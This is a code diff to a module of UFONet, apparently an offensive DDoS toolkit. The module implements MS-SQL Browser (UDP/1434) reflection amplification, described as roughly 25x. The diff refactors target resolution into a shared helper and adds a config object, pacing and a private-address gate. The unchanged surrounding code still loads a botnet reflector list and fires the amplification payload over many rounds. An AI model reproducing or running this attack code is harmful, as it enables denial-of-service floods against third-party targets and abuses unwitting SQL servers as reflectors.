@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, random, socket
 from urllib.parse import urlparse
@@ -24,7 +25,8 @@ except ImportError:
 mssql_file = "botnet/mssql.txt"
 
 # UFONet MS-SQL Resolution Amplification (PHANTOM) - amp factor ~25x (UDP/1434 ping packet)
-def phantomize(ip, rounds):
+def phantomize(ip, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     n=0
     try:
         from core._botnet import load_botnet_file, warn_placeholders
@@ -37,6 +39,7 @@ def phantomize(ip, rounds):
             return
         payload = b'\x02'
         for x in range(int(rounds)):
+            cfg.pace()
             n += 1
             print("[Info] [AI] [PHANTOM] Cloaking 'apparition' ["+str(n)+"] through SQL Browser! -> [SLOWING!]")
             for r in reflectors:
@@ -51,23 +54,13 @@ def phantomize(ip, rounds):
         print("[Error] [AI] [PHANTOM] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class MSSQL(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] MS-SQL Amplification (PHANTOM) is ready to fire: [", rounds, "apparitions ]")
         target = target_host_port(target)[0]
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                url = urlparse(target)
-                a = r.resolve(url.netloc, "A")
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [PHANTOM] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [PHANTOM] " + str(_gate))
             return
-        phantomize(ip, rounds)
+        phantomize(ip, rounds, cfg)
